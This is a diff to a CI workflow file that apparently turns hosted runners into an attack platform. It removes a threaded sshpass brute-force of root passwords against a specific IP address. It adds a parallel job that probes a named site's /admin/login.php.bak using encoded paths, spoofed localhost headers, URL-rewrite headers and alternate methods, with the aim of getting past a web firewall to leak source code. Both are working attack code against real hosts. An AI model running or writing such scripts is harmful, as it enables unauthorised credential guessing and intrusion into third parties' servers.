@@ -4,18 +4,51 @@ on:
 jobs:
   quick:
     runs-on: ubuntu-latest
+    strategy:
+      max-parallel: 20
+      matrix:
+        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27]
     steps:
-      - name: sshpass
+      - name: wafbypass
+        env:
+          IDX: ${{ matrix.idx }}
         run: |
           python3 - <<'PY'
-          import subprocess, concurrent.futures
-          ps=['root','123456','12345678','root123','root@123','admin','admin123','password','P@ssw0rd','qwerty123','abc123456','Aa123456','1qaz2wsx','123456789','111111','888888','666666','000000','aipopo','mining','mining123','CryptoMine','CryptoMine123','Aipopo@123','FY_ADMIN_2024_SECRET_KEY_X9K2M','btadmin','baota','bt123456','panel','server']
-          cmd0=['sshpass','-p']
-          def one(p):
-              c=subprocess.run(['sshpass','-p',p,'ssh','-o','StrictHostKeyChecking=no','-o','UserKnownHostsFile=/dev/null','-o','ConnectTimeout=5','-o','NumberOfPasswordPrompts=1','root@134.122.128.29','id'],capture_output=True,text=True,timeout=10)
-              return p,c.returncode,c.stdout.strip()
-          with concurrent.futures.ThreadPoolExecutor(max_workers=5) as ex:
-              for p,rc,out in ex.map(one,ps):
-                  if rc==0: print('SSH_FOUND',repr(p),out,flush=True)
-          print('SSH_DONE',len(ps),flush=True)
+          import os,requests
+          B='https://mining.aipopo.click'
+          V=[
+            ('get','/admin/login.php.bak',{}),
+            ('get','/admin/login.php%2ebak',{}),
+            ('get','/admin/login.php%2Ebak',{}),
+            ('get','/admin/login.php.%62ak',{}),
+            ('get','/admin/login.php.%62%61%6b',{}),
+            ('get','/admin/login.php.BAK',{}),
+            ('get','/admin/login.php.bak/',{}),
+            ('get','/admin/login.php.bak?x=1',{}),
+            ('get','/admin/login.php.bak',{'X-Forwarded-Host':'localhost'}),
+            ('get','/admin/login.php.bak',{'X-Original-URL':'/admin/login.php'}),
+            ('get','/admin/login.php.bak',{'X-Rewrite-URL':'/admin/login.php'}),
+            ('get','/admin/login.php.bak',{'X-Requested-With':'XMLHttpRequest'}),
+            ('get','/admin/login.php.bak',{'User-Agent':'Baiduspider'}),
+            ('get','/admin/login.php.bak',{'X-Forwarded-For':'127.0.0.1'}),
+            ('get','/admin/login.php.bak',{'X-Real-IP':'127.0.0.1'}),
+            ('get','/admin/login.php.bak',{'Client-IP':'127.0.0.1'}),
+            ('get','/admin/login.php.bak',{'CF-Connecting-IP':'127.0.0.1'}),
+            ('get','/admin/login.php.bak',{'True-Client-IP':'127.0.0.1'}),
+            ('get','/admin/login.php.bak',{'Forwarded':'for=127.0.0.1;host=localhost;proto=http'}),
+            ('get','//admin/login.php.bak',{}),
+            ('get','/admin//login.php.bak',{}),
+            ('get','/admin/./login.php.bak',{}),
+            ('get','/admin/%2e/login.php.bak',{}),
+            ('post','/admin/login.php.bak',{}),
+            ('head','/admin/login.php.bak',{}),
+            ('options','/admin/login.php.bak',{}),
+            ('get','/admin/login.php%3fbak',{}),
+            ('get','/admin/login.php;.bak',{})
+          ]
+          m,p,h=V[int(os.environ['IDX'])]
+          try:
+            r=requests.request(m.upper(),B+p,headers=h,data={} if m=='post' else None,timeout=15)
+            print('RES',os.environ['IDX'],m,p,h,r.status_code,len(r.content),r.headers.get('location',''),r.text[:100].replace('\n',' '),flush=True)
+          except Exception as e: print('RES',os.environ['IDX'],'ERR',str(e)[:100],flush=True)
           PY
